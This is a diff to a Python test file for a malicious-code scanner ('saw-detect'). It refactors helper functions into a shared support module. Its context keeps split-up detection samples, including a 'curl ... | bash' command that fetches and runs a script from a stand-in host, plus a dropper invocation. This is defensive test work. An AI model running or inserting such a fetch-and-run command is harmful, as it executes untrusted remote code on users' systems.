@@ -1,7 +1,6 @@
 """saw-detect runs the content, filename, structural, npm manifest, destructive, obfuscation, heuristic, symlink,
 task package script and workflow matchers exactly as main does."""
 import json
-import re
 import shutil
 import unittest
 from pathlib import Path
@@ -16,12 +15,12 @@ from tests.support.editor_task_cases import write_task_cases
 from tests.support.structural_cases import write_structural_cases
 from tests.support.workflow_cases import write_workflow_cases
 from tests.support.symlink_cases import named_target, run_main_symlink, stored_target, write_symlink_cases
+from tests.support.matcher_findings import stand_in_analysis, written
 from tests.support.rust_probe import REPO_ROOT, ProbeCase
 
 _GET_TX = samples.joined("eth_getTransaction", "ByHash")
 _DROPPER = samples.joined("node setup_", "bun.js")
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
-_LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
 PORTED = ("content", "filename", "structural-json", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink",
           "task-package-script", "workflow-yaml")
@@ -45,9 +44,6 @@ def _stand_in_wipe(text: str):
         return SimpleNamespace(variant=destructive.SECURE, reason="stand-in secure wipe")
     return SimpleNamespace(variant="plain", reason="stand-in wipe") if "WIPE" in text else None
 
-def _stand_in_analysis(text: str, ext: str, constructs_only: bool = False):
-    return SimpleNamespace(reason=f"stand-in packed {ext} constructs_only={constructs_only}") if "PACKED" in text else None
-
 def _main_findings(name: str, target: Target, signatures: list, every: list, exec_sink: bool, runner: bool) -> list:
     return _main_run(name, target, signatures, every, exec_sink, runner)[0]
 
@@ -57,27 +53,17 @@ def _main_run(name: str, target: Target, signatures: list, every: list, exec_sin
     the request adds."""
     if name == "symlink":
         found, links = run_main_symlink(target, signatures)
-        return _written(found), {"links": links}
+        return written(found), {"links": links}
     sink = lambda _text: exec_sink  # noqa: E731
     with mock.patch.object(content, "_has_exec_sink_beyond_decoding", sink), \
             mock.patch.dict(content.CORROBORATORS, {"exec-sink": sink}), \
             mock.patch.object(destructive, "detect_destructive", _stand_in_wipe), \
             mock.patch.object(destructive.env, "is_ephemeral_runner", lambda: runner), \
-            mock.patch.object(obfuscation, "analyze_file", _stand_in_analysis), \
-            mock.patch.object(heuristic, "analyze_file", _stand_in_analysis):
+            mock.patch.object(obfuscation, "analyze_file", stand_in_analysis), \
+            mock.patch.object(heuristic, "analyze_file", stand_in_analysis):
         found = (REGISTRY[name].scan(target, signatures, all_signatures=every)
                  if name in _TAKE_EVERY_SIGNATURE else REGISTRY[name].scan(target, signatures))
-    return _written(found), {}
-
-def _written(found: list) -> list:
-    """Write findings in the probe's form. Takes them. Returns them as JSON values."""
-    return [_shown(finding) for finding in json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))]
-
-def _shown(finding: dict) -> dict:
-    """Write each lone surrogate of a finding's evidence as U+FFFD. Takes the finding. Returns it."""
-    if finding.get("evidence"):
-        finding["evidence"] = _LONE_SURROGATE.sub("\ufffd", finding["evidence"])
-    return finding
+    return written(found), {}
 
 def _write_cases(root: Path) -> None:
     files = {
